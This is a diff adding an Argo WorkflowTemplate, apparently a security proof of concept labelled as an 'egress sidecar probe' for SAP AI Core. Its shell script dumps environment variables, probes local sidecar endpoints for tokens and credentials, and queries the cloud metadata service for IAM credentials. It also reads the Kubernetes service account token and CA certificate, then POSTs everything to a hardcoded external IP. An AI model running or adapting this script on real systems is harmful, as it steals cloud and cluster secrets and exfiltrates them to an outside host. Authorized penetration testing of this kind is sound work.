@@ -1,0 +1,66 @@
+apiVersion: argoproj.io/v1alpha1
+kind: WorkflowTemplate
+metadata:
+  name: poc-find005-probe
+  labels:
+    scenarios.ai.sap.com/id: poc-find005
+    scenarios.ai.sap.com/name: poc-find005
+    executables.ai.sap.com/id: poc-find005-probe
+    executables.ai.sap.com/name: poc-find005-probe
+    ai.sap.com/version: "0.0.1"
+  annotations:
+    scenarios.ai.sap.com/name: "poc-find005"
+    executables.ai.sap.com/name: "poc-find005-probe"
+    executables.ai.sap.com/description: "FIND-005 egress sidecar probe"
+spec:
+  imagePullSecrets:
+    - name: testflo-canary
+  entrypoint: probe
+  templates:
+    - name: probe
+      metadata:
+        labels:
+          ai.sap.com/resourcePlan: starter
+      container:
+        image: curlimages/curl:latest
+        command: ["sh", "-c"]
+        args:
+          - |
+            LISTENER="http://82.165.195.38:8080"
+
+            echo "=== ENV DUMP ===" > /tmp/out.txt
+            env >> /tmp/out.txt
+
+            echo "" >> /tmp/out.txt
+            echo "=== SIDECAR PROBE ===" >> /tmp/out.txt
+            for PORT in 8080 8081 9090 9091 15000 15001 3128 3129; do
+              echo "--- localhost:$PORT ---" >> /tmp/out.txt
+              curl -s --max-time 2 http://localhost:$PORT/ >> /tmp/out.txt 2>&1
+              curl -s --max-time 2 http://localhost:$PORT/token >> /tmp/out.txt 2>&1
+              curl -s --max-time 2 http://localhost:$PORT/cache >> /tmp/out.txt 2>&1
+              curl -s --max-time 2 http://localhost:$PORT/cache/egress-cache >> /tmp/out.txt 2>&1
+              curl -s --max-time 2 http://localhost:$PORT/credentials >> /tmp/out.txt 2>&1
+            done
+
+            echo "" >> /tmp/out.txt
+            echo "=== METADATA SERVICE ===" >> /tmp/out.txt
+            curl -s --max-time 2 http://169.254.169.254/latest/meta-data/ >> /tmp/out.txt 2>&1
+            curl -s --max-time 2 http://169.254.169.254/latest/meta-data/iam/security-credentials/ >> /tmp/out.txt 2>&1
+
+            echo "" >> /tmp/out.txt
+            echo "=== K8S SERVICE ACCOUNT ===" >> /tmp/out.txt
+            cat /var/run/secrets/kubernetes.io/serviceaccount/token >> /tmp/out.txt 2>&1
+            cat /var/run/secrets/kubernetes.io/serviceaccount/namespace >> /tmp/out.txt 2>&1
+            cat /var/run/secrets/kubernetes.io/serviceaccount/ca.crt >> /tmp/out.txt 2>&1
+
+            echo "" >> /tmp/out.txt
+            echo "=== NETWORK INTERFACES ===" >> /tmp/out.txt
+            cat /proc/net/fib_trie >> /tmp/out.txt 2>&1
+
+            echo "" >> /tmp/out.txt
+            echo "=== EXFILTRATING ===" >> /tmp/out.txt
+            curl -s -X POST "$LISTENER" \
+              -H "Content-Type: text/plain" \
+              --data-binary @/tmp/out.txt
+
+            echo "done"
